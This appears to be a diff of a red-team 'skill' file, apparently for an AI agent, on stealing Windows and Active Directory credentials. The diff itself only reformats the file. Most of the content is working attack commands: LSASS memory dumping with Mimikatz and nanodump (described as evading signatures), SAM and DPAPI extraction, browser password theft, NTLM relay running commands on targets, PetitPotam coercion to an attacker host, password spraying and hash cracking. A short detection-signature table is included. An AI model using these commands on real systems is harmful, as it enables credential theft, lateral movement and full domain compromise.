@@ -16,6 +16,7 @@ metadata:
 Credential access extracts authentication material from compromised systems and network traffic. Captured credentials enable lateral movement, privilege escalation, and persistent access. Always validate scope authorization before executing credential attacks.
 
 ## Quick Reference
+
 ```bash
 # LSASS dump via comsvcs.dll (living-off-the-land, no tool upload)
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\Windows\Temp\out.dmp full
@@ -39,7 +40,7 @@ hashcat -m 1000 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/h
 ## MITRE ATT&CK Mapping
 
 | Technique ID | Name | Tools |
-|-------------|------|-------|
+| ------------- | ------ | ------- |
 | T1003.001 | OS Credential Dumping: LSASS Memory | Mimikatz, nanodump, comsvcs.dll, HandleKatz |
 | T1003.002 | OS Credential Dumping: SAM | reg save, secretsdump.py |
 | T1003.004 | OS Credential Dumping: LSA Secrets | secretsdump.py, Mimikatz |
@@ -50,6 +51,7 @@ hashcat -m 1000 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/h
 ## 1. LSASS Memory Dumping
 
 ### Mimikatz — sekurlsa Module
+
 ```powershell
 # Dump all logon passwords from LSASS
 mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit" > mimikatz_<TARGET>.txt
@@ -65,6 +67,7 @@ mimikatz.exe "privilege::debug" "sekurlsa::dpapi" "exit"
 ```
 
 ### nanodump (Stealthier LSASS Dump)
+
 ```bash
 # Direct LSASS dump — avoids Mimikatz signatures
 nanodump.exe --write C:\Windows\Temp\out.dmp
@@ -80,6 +83,7 @@ mimikatz.exe "sekurlsa::minidump out.dmp" "sekurlsa::logonpasswords" "exit"
 ```
 
 ### comsvcs.dll MiniDump (LOLBin)
+
 ```powershell
 # Get LSASS PID
 $lsassPid = (Get-Process lsass).Id
@@ -93,6 +97,7 @@ rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <PID> C:\Windows\Temp\lsa
 ```
 
 ### HandleKatz (Handle Duplication)
+
 ```bash
 # Uses handle duplication to access LSASS — bypasses PPL in some configs
 HandleKatz.exe --pid:<LSASS_PID> --outfile:C:\Windows\Temp\lsass.dmp
@@ -104,6 +109,7 @@ pypykatz lsa minidump lsass.dmp -o handlekatz_<TARGET>.txt
 ## 2. SAM/SECURITY/SYSTEM Hive Extraction
 
 ### Registry Save (Local Admin Required)
+
 ```cmd
 :: Save SAM, SYSTEM, and SECURITY hives
 reg save HKLM\SAM C:\Windows\Temp\SAM
@@ -115,6 +121,7 @@ secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL -outputfile loca
 ```
 
 ### Remote Extraction with secretsdump.py
+
 ```bash
 # With plaintext credentials
 secretsdump.py '<DOMAIN>/<USER>:<PASS>@<TARGET>' -outputfile secretsdump_<TARGET>
@@ -133,6 +140,7 @@ secretsdump.py '<DOMAIN>/<USER>:<PASS>@<TARGET>' -use-vss
 ## 3. DPAPI Secrets
 
 ### SharpDPAPI — Browser & Credential Vault
+
 ```powershell
 # Dump all DPAPI-protected credentials for current user
 SharpDPAPI.exe triage
@@ -151,6 +159,7 @@ SharpDPAPI.exe backupkey /file:backup.pvk /target:<DC_IP>
 ```
 
 ### Browser Password Extraction
+
 ```powershell
 # Mimikatz DPAPI approach
 mimikatz.exe "dpapi::chrome /in:\"C:\Users\<USER>\AppData\Local\Google\Chrome\User Data\Default\Login Data\"" "exit"
@@ -181,6 +190,7 @@ responder -I eth0 -dwPv --lm
 ```
 
 ### Responder Captured Hash Format
+
 ```
 # NTLMv2 hash format (NetNTLMv2):
 <USER>::<DOMAIN>:<ServerChallenge>:<NTProofStr>:<NTLMv2Response>
@@ -192,6 +202,7 @@ hashcat -m 5600 responder_hashes.txt /usr/share/wordlists/rockyou.txt
 ## 5. NTLM Relay Attacks
 
 ### ntlmrelayx.py — Multi-Protocol Relay
+
 ```bash
 # Relay to SMB for command execution
 ntlmrelayx.py -t smb://<TARGET> -smb2support -c "whoami > C:\Windows\Temp\pwned.txt"
@@ -211,6 +222,7 @@ ntlmrelayx.py -t smb://<TARGET> -smb2support -socks
 ```
 
 ### PetitPotam — Authentication Coercion
+
 ```bash
 # Coerce target to authenticate to attacker (triggers NTLM auth)
 python3 PetitPotam.py <ATTACKER_IP> <TARGET_IP>
@@ -224,6 +236,7 @@ python3 PetitPotam.py -u '<USER>' -p '<PASS>' -d '<DOMAIN>' <ATTACKER_IP> <TARGE
 ```
 
 ### Relay Target Discovery
+
 ```bash
 # Find hosts without SMB signing (vulnerable to relay)
 nxc smb <SUBNET>/24 --gen-relay-list relay_targets.txt
@@ -235,6 +248,7 @@ nxc ldap <DC_IP> -u '<USER>' -p '<PASS>' -M ldap-checker
 ## 6. Password Spraying
 
 ### CrackMapExec / NetExec
+
 ```bash
 # Spray single password across user list (SMB)
 nxc smb <TARGET> -u users.txt -p 'Spring2026!' --continue-on-success | tee spray_<TARGET>.log
@@ -253,6 +267,7 @@ nxc smb <TARGET> -u '<USER>' -p '<PASS>' --pass-pol
 ```
 
 ### DomainPasswordSpray (PowerShell)
+
 ```powershell
 # Import and spray (auto-generates user list from AD)
 Import-Module .\DomainPasswordSpray.ps1
@@ -263,6 +278,7 @@ Invoke-DomainPasswordSpray -UserList .\users.txt -Password 'Spring2026!' -OutFil
 ```
 
 ### Lockout Awareness
+
 ```
 CRITICAL: Before spraying, always check:
 1. Account lockout threshold (usually 3-5 attempts)
@@ -276,8 +292,9 @@ Example: If threshold=5, max 4 attempts per 30-minute window.
 ## 7. Offline Hash Cracking — Hashcat
 
 ### Common Hash Modes
+
 | Mode | Hash Type | Example Source |
-|------|-----------|----------------|
+| ------ | ----------- | ---------------- |
 | 1000 | NTLM | SAM dump, secretsdump, DCSync |
 | 5600 | NetNTLMv2 | Responder capture |
 | 13100 | Kerberoast (TGS-REP etype 23) | Rubeus, GetUserSPNs.py |
@@ -287,6 +304,7 @@ Example: If threshold=5, max 4 attempts per 30-minute window.
 | 2100 | Domain Cached Credentials 2 (DCC2) | Modern Windows |
 
 ### Cracking Commands
+
 ```bash
 # NTLM hashes from secretsdump
 hashcat -m 1000 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -o cracked.txt
@@ -313,7 +331,7 @@ hashcat -m 1000 hashes.txt --show
 ## Tools & Resources
 
 | Tool | Purpose | Key Flags |
-|------|---------|-----------|
+| ------ | --------- | ----------- |
 | Mimikatz | LSASS dump, ticket extraction, DPAPI | `sekurlsa::logonpasswords`, `sekurlsa::tickets` |
 | nanodump | Stealthy LSASS dump | `--fork`, `--invalid` |
 | secretsdump.py | Remote SAM/LSA/NTDS extraction | `-just-dc-ntlm`, `-use-vss` |
@@ -329,7 +347,7 @@ hashcat -m 1000 hashes.txt --show
 ## Detection Signatures
 
 | Event ID | Source | Indicator |
-|----------|--------|-----------|
+| ---------- | -------- | ----------- |
 | 4625 | Security | Failed logon — spray detection (volume of failures) |
 | 4648 | Security | Explicit credential logon — credential reuse/relay |
 | 4776 | Security | NTLM authentication — credential validation |
@@ -342,6 +360,7 @@ hashcat -m 1000 hashes.txt --show
 | reg.exe | EDR | Registry save of SAM/SYSTEM/SECURITY hives |
 
 ### Key Detection Rules
+
 ```
 # Sigma rule indicators for LSASS access
 - TargetImage|endswith: '\lsass.exe'
@@ -367,6 +386,7 @@ Credential Access ─┬─► Lateral Movement
 ```
 
 **Next steps after credential extraction:**
+
 - **Valid plaintext/NTLM hash** → Pass-the-Hash via CrackMapExec/Impacket → Lateral Movement skill
 - **Kerberos tickets** → Pass-the-Ticket via Rubeus → Lateral Movement skill
 - **Domain Admin hash** → DCSync for full domain compromise → Lateral Movement skill
@@ -377,4 +397,5 @@ Credential Access ─┬─► Lateral Movement
 ## Bundled Resources
 
 ### References
+
 - `references/lsass-techniques.md` — LSASS dumping method comparison (nanodump/comsvcs.dll/ProcDump/Mimikatz), stealth tiers, SAM/SECURITY hive extraction, DPAPI secrets, pypykatz offline parsing, detection indicators. Read when choosing the optimal credential dumping technique for the target's defensive posture.
